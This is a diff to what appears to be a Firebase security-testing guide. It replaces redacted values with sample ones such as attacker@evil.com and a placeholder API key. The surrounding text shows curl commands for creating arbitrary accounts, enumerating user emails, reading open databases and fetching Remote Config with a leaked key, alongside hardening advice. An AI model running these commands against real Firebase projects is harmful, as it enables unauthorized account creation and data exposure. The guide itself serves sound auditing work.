@@ -18,15 +18,15 @@ Firebase Console → Authentication → Sign-in method → Email/Password: Enabl
 # Create arbitrary account via API
 curl -X POST \
   -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>","password":"Password123!","returnSecureToken":true}' \
-  "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=AIza<REDACTED>"
+  -d '{"email":"attacker@evil.com","password":"Password123!","returnSecureToken":true}' \
+  "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=AIzaXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX"
 ```
 
 **Successful Attack Response:**
 ```json
 {
   "idToken": "eyJhbGciOiJSUzI1NiIs...",
-  "email": "<EMAIL-REDACTED>",
+  "email": "attacker@evil.com",
   "refreshToken": "AGEhc0C...",
   "expiresIn": "3600",
   "localId": "abc123xyz"
@@ -51,7 +51,7 @@ Or use Admin SDK for user creation only:
 // Server-side only user creation
 const admin = require('firebase-admin');
 admin.auth().createUser({
-  email: '<EMAIL-REDACTED>',
+  email: 'user@example.com',
   password: 'securePassword123'
 });
 ```
@@ -135,7 +135,7 @@ curl "https://PROJECT.firebaseio.com/users.json?auth=eyJhbGciOiJSUzI1NiIs..."
 ```bash
 curl -X POST \
   -H "Content-Type: application/json" \
-  -d '{"identifier":"<EMAIL-REDACTED>","continueUri":"https://localhost"}' \
+  -d '{"identifier":"victim@company.com","continueUri":"https://localhost"}' \
   "https://identitytoolkit.googleapis.com/v1/accounts:createAuthUri?key=AIzaXXXXXX"
 ```
 
@@ -199,7 +199,7 @@ curl "https://PROJECT-ID.firebaseio.com/orders.json"
 {
   "users": {
     "user123": {
-      "email": "<EMAIL-REDACTED>",
+      "email": "john@example.com",
       "phone": "+1234567890",
       "address": "123 Main St"
     }
@@ -593,7 +593,7 @@ exports.processPayment = functions.https.onCall(async (data, context) => {
 
 **Exploitation:**
 ```bash
-curl -H "x-goog-api-key: AIza<REDACTED>" \
+curl -H "x-goog-api-key: AIzaXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX" \
   "https://firebaseremoteconfig.googleapis.com/v1/projects/PROJECT-ID/remoteConfig"
 ```
 
@@ -739,7 +739,7 @@ Raw DEX strings               → strings command output
 **API Key Format:**
 ```
 AIza[A-Za-z0-9_-]{35}
-Example: AIza<REDACTED>
+Example: AIzaSyA1B2C3D4E5F6G7H8I9J0K1L2M3N4O5P6Q
 ```
 
 **What Attackers Can Do With API Key:**
@@ -776,7 +776,7 @@ Firebase Console → Project Settings → API Keys:
 ```bash
 # Authentication Tests
 curl -X POST -H "Content-Type: application/json" \
-  -d '{"email":"<EMAIL-REDACTED>","password":"Test123!","returnSecureToken":true}' \
+  -d '{"email":"test@test.com","password":"Test123!","returnSecureToken":true}' \
   "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key=API_KEY"
 
 # Anonymous Auth
